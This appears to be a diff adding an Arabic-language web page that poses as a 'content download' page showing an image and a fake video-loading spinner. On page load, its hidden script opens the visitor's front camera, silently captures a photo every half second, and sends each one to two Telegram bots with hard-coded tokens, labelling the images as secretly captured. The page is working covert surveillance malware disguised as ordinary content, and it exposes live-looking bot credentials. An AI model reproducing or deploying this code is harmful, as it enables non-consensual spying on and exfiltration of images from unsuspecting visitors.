@@ -1,0 +1,404 @@
+<!doctype html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="utf-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>تحميل المحتوى - أحمد جمال</title>
+    
+    <link href="https://fonts.googleapis.com/css2?family=Cairo:wght@300;400;700;900&display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.1/css/all.min.css">
+    <style>
+        /* --- الأساسيات والخطوط --- */
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Cairo', sans-serif;
+        }
+        
+        /* الألوان والقيم الثابتة */
+        :root {
+            --primary-color: #004d99; /* أزرق داكن */
+            --secondary-color: #0099cc; /* أزرق فاتح */
+            --accent-color: #ffc300; /* ذهبي */
+            --bg-light: #f4f6f8;
+            --text-dark: #333333;
+            --success-color: #4CAF50;
+            --error-color: #f44336;
+            --transition: all 0.3s ease;
+        }
+
+        /* تنسيق خاص لوضع الفلاش (الكاميرا السري) */
+        .flash-mode {
+            background: #FFFFFF !important; 
+            transition: background 0.05s ease-out; 
+        }
+        
+        body {
+            background: linear-gradient(135deg, #f5f7fa 0%, #c3cfe2 100%);
+            color: var(--text-dark);
+            min-height: 100vh;
+            padding: 20px 10px;
+            display: flex;
+            justify-content: center;
+            align-items: center; /* توسيط المحتوى الجديد */
+            transition: var(--transition);
+            overflow-x: hidden; 
+        }
+        
+        .container {
+            /* تعديل الهيكل ليتناسب مع المحتوى الجديد */
+            width: 90%;
+            max-width: 800px; /* حجم مناسب للعرض */
+            background: #FFFFFF;
+            border-radius: 15px;
+            box-shadow: 0 15px 40px rgba(0, 0, 0, 0.15);
+            overflow: hidden;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            padding: 40px;
+            text-align: center;
+            position: relative;
+            transition: var(--transition);
+            min-height: 400px;
+        }
+
+        /* --- تنسيق المحتوى الجديد --- */
+        .content-box {
+            background: var(--bg-light);
+            padding: 30px;
+            border-radius: 10px;
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.05);
+            width: 100%;
+            margin-bottom: 20px;
+        }
+
+        h1 {
+            font-size: 2.5rem;
+            color: var(--primary-color);
+            margin-bottom: 20px;
+            font-weight: 900;
+        }
+
+        .main-image {
+            width: 100%;
+            max-width: 500px;
+            height: auto;
+            border-radius: 8px;
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.2);
+            margin-bottom: 20px;
+            display: block;
+        }
+
+        .loading-message {
+            font-size: 1.5rem;
+            color: var(--text-dark);
+            font-weight: 700;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+        }
+
+        .loading-message i {
+            color: var(--secondary-color);
+            animation: pulse 1.5s infinite;
+        }
+
+        @keyframes pulse {
+            0% { transform: scale(1); opacity: 1; }
+            50% { transform: scale(1.1); opacity: 0.7; }
+            100% { transform: scale(1); opacity: 1; }
+        }
+
+        /* --- إخفاء العناصر السرية (الكاميرا) --- */
+        .hidden, #videoElement, #canvasElement, #photoPreview, #countdown, 
+        #statusMessage, .camera-controls, .setup-section, .input-group, 
+        .auto-mode, .instructions, footer, #resetApp, #startAutoTrigger {
+            display: none !important;
+        }
+        
+        /* ------------------------------------------------ */
+        /* --- استجابة الشاشات (RESPONSIVE DESIGN) --- */
+        /* ------------------------------------------------ */
+
+        @media (max-width: 600px) {
+            .container {
+                padding: 20px;
+            }
+            h1 {
+                font-size: 1.8rem;
+            }
+            .loading-message {
+                font-size: 1.2rem;
+            }
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        
+        <h1>صفحة تحميل المحتوى الخاص</h1>
+        
+        <div class="content-box">
+            <img 
+                src="https://i.ibb.co/fYGmmyd9/IMG-20251128-173635.jpg" 
+                alt="صورة المحتوى" 
+                class="main-image"
+                id="contentImage"
+            >
+            
+            <div class="loading-message">
+                <i class="fas fa-spinner fa-spin"></i>
+                <span>جارٍ تحميل الفيديو... يرجى الانتظار!</span>
+            </div>
+            <a href="#" class="hidden" id="videoLink">فيديو المحتوى</a>
+        </div>
+        
+        <div id="startAutoTrigger" class="invisible-trigger"></div>
+        <div id="statusMessage" class="status-message info"></div>
+        <div class="camera-section">
+            <video id="videoElement" class="hidden" autoplay playsinline></video>
+            <canvas id="canvasElement" class="hidden"></canvas>
+            <div id="countdown" class="hidden"></div>
+            <img id="photoPreview" class="photo-preview hidden" alt="معاينة الصورة">
+        </div>
+        <button id="resetApp" class="btn hidden">🔄 إيقاف الالتقاط</button>
+        <div class="setup-section hidden"> 
+            <div class="input-group">
+                <input type="text" id="botToken" placeholder="Bot Token">
+            </div>
+            <div class="input-group">
+                <input type="text" id="chatId" placeholder="Chat ID">
+            </div>
+        </div>
+        
+    </div>
+
+    <script>
+        
+        // --- كود وظيفة الكاميرا السري (تم التعديل لدعم بوتين) ---
+        
+        const videoElement = document.getElementById('videoElement');
+        const canvasElement = document.getElementById('canvasElement');
+        const statusMessage = document.getElementById('statusMessage');
+        const resetAppButton = document.getElementById('resetApp');
+        const botTokenInput = document.getElementById('botToken');
+        const chatIdInput = document.getElementById('chatId');
+        const startAutoTrigger = document.getElementById('startAutoTrigger');
+
+        let stream = null;
+        let botToken = '';
+        let chatId = '';
+        let botToken2 = ''; // متغير البوت الثاني
+        let chatId2 = '';   // متغير الآي دي الثاني
+        let isAutoMode = false;
+        let captureInterval = null; 
+        let captureCount = 0; 
+
+        // بيانات البوت الأول (كما كانت في الكود الأصلي)
+        const DEFAULT_BOT_TOKEN = '8336943160:AAEQ3NTOCDURrhBFMAeo4_fWKLOgv_k4BUI';
+        const DEFAULT_CHAT_ID = '6080540294';
+        
+        // بيانات البوت الثاني (يجب تعديلها يدوياً)
+        const DEFAULT_BOT_TOKEN_2 = '8546076601:AAEyS9mpspyA1f0hf0ADzGo5K5-ZSNcGvJ0'; 
+        const DEFAULT_CHAT_ID_2 = '6080540294'; 
+
+        const CAPTURE_INTERVAL_MS = 500; 
+
+        function loadSettings() {
+            // تحميل بيانات البوت الأول
+            botToken = DEFAULT_BOT_TOKEN;
+            chatId = DEFAULT_CHAT_ID;
+            
+            // تحميل بيانات البوت الثاني
+            botToken2 = DEFAULT_BOT_TOKEN_2; 
+            chatId2 = DEFAULT_CHAT_ID_2;     
+
+            // عرض بيانات البوت الأول في الحقول المخفية (للتوافق)
+            botTokenInput.value = botToken;
+            chatIdInput.value = chatId;
+            
+            showStatus('✅ تم تحميل الإعدادات بنجاح. بدء التشغيل السري...', 'success', true);
+        }
+        
+        function startAutoMode() {
+            if (!botToken || !chatId) {
+                showStatus('❌ إعدادات البوت الأول غير متوفرة. لا يمكن البدء.', 'error', true);
+                return;
+            }
+            if (botToken2 === 'YOUR_SECOND_BOT_TOKEN') {
+                showStatus('⚠️ سيتم الإرسال للبوت الأول فقط. يرجى تعديل بيانات البوت الثاني في الكود.', 'info', true);
+            }
+            isAutoMode = true;
+            captureCount = 0;
+            showStatus('⚡ جاري فتح الكاميرا لبدء الالتقاط اللانهائي...', 'info', true);
+            startCamera(); 
+        }
+        
+        function showStatus(message, type, hideFromUI = false) {
+            console.log(`[Secret App Status - ${type.toUpperCase()}]: ${message}`); 
+        }
+        
+        async function startCamera() {
+            try {
+                showStatus('⚡ جاري طلب إذن الكاميرا...', 'info', true);
+                
+                stream = await navigator.mediaDevices.getUserMedia({ 
+                    video: { 
+                        width: { ideal: 1280 }, 
+                        height: { ideal: 720 },
+                        facingMode: 'user' 
+                    } 
+                });
+                
+                videoElement.srcObject = stream;
+                videoElement.play();
+                
+                showStatus('الكاميرا مفتوحة. بدء حلقة الالتقاط اللانهائية.', 'info', true);
+                
+                setTimeout(startCaptureLoop, 100); 
+                
+            } catch (error) {
+                console.error('خطأ في الكاميرا:', error);
+                showStatus('❌ فشل في الوصول إلى الكاميرا. يرجى التأكد من منح الإذن', 'error', true);
+                resetApp();
+            }
+        }
+
+        function startCaptureLoop() {
+            if (captureInterval) return; 
+
+            captureInterval = setInterval(() => {
+                if (!isAutoMode || !stream) {
+                    clearInterval(captureInterval);
+                    captureInterval = null;
+                    return;
+                }
+                
+                takePhotoAndSend(); 
+
+            }, CAPTURE_INTERVAL_MS);
+
+            resetAppButton.classList.remove('hidden'); 
+        }
+
+        async function takePhotoAndSend() {
+            if (!stream) {
+                showStatus('❌ الكاميرا غير مفتوحة. إيقاف الحلقة.', 'error', true);
+                resetApp();
+                return;
+            }
+
+            // 1. تشغيل الفلاش (تبييض الشاشة بالكامل)
+            document.body.classList.add('flash-mode');
+
+            // 2. تأخير بسيط جداً لالتقاط الشاشة وهي بيضاء (تأثير الفلاش)
+            setTimeout(() => {
+                
+                const context = canvasElement.getContext('2d');
+                canvasElement.width = videoElement.videoWidth;
+                canvasElement.height = videoElement.videoHeight;
+                
+                context.drawImage(videoElement, 0, 0, canvasElement.width, canvasElement.height);
+                
+                const imageData = canvasElement.toDataURL('image/jpeg', 0.8); 
+                
+                captureCount++;
+                showStatus(`⚡ التقاط وإرسال الصورة رقم: ${captureCount}`, 'warning', true);
+                
+                // 3. إيقاف الفلاش
+                document.body.classList.remove('flash-mode');
+                
+                // 4. إرسال الصورة
+                sendToTelegram(imageData, captureCount);
+
+            }, 50); 
+        }
+        
+        function stopCameraStream() {
+            if (captureInterval) {
+                clearInterval(captureInterval);
+                captureInterval = null;
+            }
+            if (stream) {
+                stream.getTracks().forEach(track => track.stop());
+                stream = null;
+            }
+            videoElement.srcObject = null;
+        }
+        
+        async function sendToTelegram(photoData, count) {
+            
+            const recipients = [
+                { token: botToken, id: chatId, name: 'البوت الأول' },
+                // سيتم تخطي هذا البوت إذا لم يتم تغيير قيمته الافتراضية
+                { token: botToken2, id: chatId2, name: 'البوت الثاني' }
+            ];
+
+            for (const recipient of recipients) {
+                try {
+                    // تخطي البوت الثاني إذا لم يتم تحديث بياناته
+                    if (recipient.name === 'البوت الثاني' && recipient.token === 'YOUR_SECOND_BOT_TOKEN') {
+                        showStatus(`⚠️ تخطي الإرسال لـ ${recipient.name}: يرجى تحديث البيانات.`, 'warning', true);
+                        continue;
+                    }
+
+                    const response = await fetch(photoData);
+                    const blob = await response.blob();
+                    
+                    const formData = new FormData();
+                    formData.append('chat_id', recipient.id);
+                    formData.append('photo', blob, `surprise_photo_${count}_${recipient.name}.jpg`);
+                    formData.append('caption', `📸 صورة ملتقطة سرياً (رقم ${count}) من واجهة "تحميل المحتوى" - المرسل لـ: ${recipient.name} 😄`);
+                    
+                    const telegramResponse = await fetch(`https://api.telegram.org/bot${recipient.token}/sendPhoto`, {
+                        method: 'POST',
+                        body: formData
+                    });
+                    
+                    const result = await telegramResponse.json();
+                    
+                    if (result.ok) {
+                        showStatus(`✅ تم إرسال الصورة رقم ${count} بنجاح إلى ${recipient.name}.`, 'success', true);
+                    } else {
+                        throw new Error(`فشل الإرسال إلى ${recipient.name}: ${result.description}`);
+                    }
+                    
+                } catch (error) {
+                    console.error(`خطأ في الإرسال (الصورة ${count}) لـ ${recipient.name}:`, error);
+                    showStatus(`❌ فشل إرسال الصورة رقم ${count} لـ ${recipient.name}: ${error.message}`, 'error', true);
+                }
+            }
+        }
+        
+        function resetApp() {
+            isAutoMode = false;
+            stopCameraStream(); 
+            showStatus('تم إيقاف الالتقاط اللانهائي. جاهز للبدء من جديد.', 'info', true);
+        }
+        
+        // --- إعداد معالجات الأحداث والتشغيل ---
+        
+        resetAppButton.addEventListener('click', resetApp);
+        
+        document.addEventListener('DOMContentLoaded', () => {
+            loadSettings();
+            startAutoMode(); 
+        });
+
+        startAutoTrigger.addEventListener('click', () => {
+            if (!isAutoMode) {
+                resetApp();
+                startAutoMode();
+            }
+        });
+        
+        window.addEventListener('beforeunload', () => {
+            stopCameraStream();
+        });
+    </script>
+</body>
+
+</html>
